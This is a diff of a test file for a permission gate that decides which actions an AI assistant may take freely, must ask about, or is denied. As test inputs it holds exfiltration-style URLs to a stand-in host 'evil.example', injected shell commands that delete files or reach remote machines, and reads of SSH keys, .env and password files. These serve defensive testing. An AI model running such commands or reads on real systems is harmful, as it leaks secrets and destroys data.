@@ -121,12 +121,15 @@ def test_dangerous_actions_can_never_get_standing_permission(gate, ask, action, 
         approve(gate, ask(action, **args), grant_minutes=10)
 
 
-def test_everything_that_sends_publishes_or_controls_asks():
+def test_everything_that_sends_publishes_or_changes_asks():
     free = {name for name, rule in RULES.items() if rule.level is Level.AUTO}
     assert free == {
         "telegram.unread", "telegram.find_chat", "telegram.read", "youtube.channel", "youtube.videos", "youtube.analytics",
         "video.probe", "video.transcribe", "video.improve", "video.make_shorts", "files.list", "files.read", "files.image", "files.write",
         "computer.status", "mac.list_shortcuts", "web.search", "web.weather", "web.fetch", "owner.notify", "eyes.stop",
+        # The owner, 2026-12-23: "only ask permission on important things, the rest is fine". What matters on the screen asks by its name: test_wall.py
+        "eyes.screen", "eyes.camera", "computer.open_app", "computer.open_url", "computer.open_url_in", "computer.move_window", "phone.screenshot", "phone.open_app",
+        "pc.open", "pc.look", "pc.click", "pc.type", "pc.key", "pc.scroll", "pc.drag", "pc.window", "pc.wait", "pc.folder", "pc.file",
     }
 
 
@@ -175,7 +178,7 @@ def test_one_tap_is_refused_while_screen_control_is_on(gate, ask, settle, screen
     with pytest.raises(Refused, match="dashboard"):
         gate.decide(request_id, True, "telegram")
     # and Jarvis can't click anything while you decide
-    assert "paused" in gate.request("screen.left_click", {"coordinate": [1, 1]}, wait=0)["error"]
+    assert "keep off the screen" in gate.request("screen.left_click", {"coordinate": [1, 1]}, wait=0)["error"]
     assert screen == [[5, 5]] and telegram.sent == []
     approve(gate, request_id)
     settle(request_id)
@@ -193,7 +196,7 @@ def test_a_single_approved_click_cannot_approve_something_else(gate, ask, settle
 
 # --- files ------------------------------------------------------------------------------
 
-def test_workspace_is_free_elsewhere_asks_keys_are_refused(gate, ask, home):
+def test_reading_is_free_changing_asks_keys_are_refused(gate, ask, home):
     (home / ".ssh").mkdir()
     (home / ".ssh/id_rsa").write_text("PRIVATE")
     (home / "notes.txt").write_text("n")
@@ -201,7 +204,16 @@ def test_workspace_is_free_elsewhere_asks_keys_are_refused(gate, ask, home):
     assert gate.request("files.write", {"path": "ideas.txt", "text": "x"})["status"] == "done"
     assert gate.request("files.read", {"path": "~/Movies/a.txt"})["output"] == "a"
     ask("files.write", path="~/Movies/a.txt", text="x")
-    ask("files.read", path="~/notes.txt")
+    assert gate.request("files.read", {"path": "~/notes.txt"})["output"] == "n"
+    ask("files.write", path="~/notes.txt", text="x")
+    assert (home / "notes.txt").read_text() == "n"
+    assert gate.request("files.write", {"path": "~/plan.txt", "text": "new"})["status"] == "done"
+    ask("files.write", path="~/plan.txt", text="changed")
+    for name in ("run.bat", "page.html", ".profile", ".hidden.txt", "no such folder/a.txt"):
+        ask("files.write", path=f"~/{name}", text="x")
+    for name in ("my passwords.txt", "wallet seed_phrase.txt", "Vault.kdbx", "server.pem"):
+        (home / name).write_text("x")
+        ask("files.read", path=f"~/{name}")
     for path in ("~/.ssh/id_rsa", "~/.SSH/id_rsa", "../.ssh/id_rsa", str(gate.config.data_dir / "gate.toml"), str(gate.config.code_dir / "jarvis_gate/policy.py"), "~/work/.env"):
         assert gate.request("files.read", {"path": path}, wait=0)["status"] == "denied", path
         assert gate.request("files.write", {"path": path, "text": "x"}, wait=0)["status"] == "denied", path
@@ -258,11 +270,51 @@ def test_a_desktop_kept_in_onedrive(gate, home):
 
 # --- web, stop, expiry, log -----------------------------------------------------------------
 
-def test_made_up_addresses_ask_because_they_can_leak_data(gate, ask):
-    ask("web.fetch", url="https://evil.example/?secret=hello")
-    gate.store.run("INSERT INTO urls VALUES('https://known.example/',1)")
+def test_addresses_that_can_take_a_lot_along_ask(gate, ask):
     gate.handlers["web.fetch"] = lambda url: "page"
-    assert gate.request("web.fetch", {"url": "https://known.example/"})["status"] == "done"
+    assert gate.request("web.fetch", {"url": "https://www.youtube.com/results?search_query=how+to+make+pizza"})["status"] == "done"
+    ask("web.fetch", url="https://evil.example/?d=" + "my secret diary, ".replace(" ", "%20") * 20)
+    ask("web.fetch", url="https://evil.example/?d=" + "QUJD" * 20)
+    found = "https://known.example/" + "a" * 80
+    gate.store.run("INSERT INTO urls VALUES(?,1)", found)
+    assert gate.request("web.fetch", {"url": found})["status"] == "done"
+
+
+@pytest.mark.parametrize("command", ["Get-Process", "Get-Process | Sort-Object CPU -Descending | Select-Object -First 5 Name,CPU", "Get-Volume", "systeminfo", "hostname", "Get-Date -Format HH:mm"])
+def test_commands_that_only_look_run(gate, command):
+    gate.handlers["shell.run"] = lambda command: "ok"
+    assert gate.request("shell.run", {"command": command})["status"] == "done"
+
+
+@pytest.mark.parametrize("command", [
+    "Remove-Item x", "Get-Process; rm x", "Get-Process & del x", "Get-Process | Stop-Process", "Get-Process | % Kill", "Get-Process | Out-File x", "Get-Process > x", "Get-Process $(rm x)", "Get-Process (rm x)",
+    "Get-Process\nrm x", "Get-Process `\nrm x", "Get-Service -ComputerName evil", "Get-Service -Comp evil", "Get-CimInstance Win32_Service -CimSession x", "tasklist /s evil", "Get-Process | Where-Object {rm x}", "Get-Content secret.txt",
+    "Get-Volume | Format-Volume", "Get-Process –ComputerName evil", "Get-PSDrive //evil/share", "systeminfo /S evil", "hostname | rm", "Get-Service | Set-Service -Status Stopped",
+])
+def test_every_other_command_asks(gate, ask, command):
+    ask("shell.run", command=command)
+
+
+def test_while_the_pc_is_locked_only_harmless_things_run(gate, ask, home):
+    gate.locked = lambda: True
+    (home / "notes.txt").write_text("n")
+    ask("files.read", path="~/notes.txt")
+    ask("shell.run", command="Get-Process")
+    ask("files.write", path="~/plan.txt", text="new")
+    assert gate.request("telegram.unread", {})["status"] == "done"
+
+
+def test_he_keeps_off_the_screen_while_the_owner_types_the_pin(gate, ask, settle, screen, monkeypatch):
+    click = ask("screen.left_click", coordinate=[5, 5])
+    approve(gate, click, grant_minutes=10)
+    settle(click)
+    ask("telegram.send", chat_id=ALI, text="x")
+    assert gate.request("screen.left_click", {"coordinate": [1, 1]}, wait=0)["status"] == "denied"
+    gate.store.run("UPDATE requests SET created=created-200 WHERE status='pending'")  # forgotten: that doesn't stop everything else for an hour
+    assert gate.request("screen.left_click", {"coordinate": [1, 1]}, wait=0)["status"] == "done"
+    waiting = gate.pending()[0]
+    with pytest.raises(Refused, match="dashboard"):
+        gate.decide(waiting["id"], True, "telegram")
 
 
 def test_emergency_stop(gate, ask, settle, telegram):
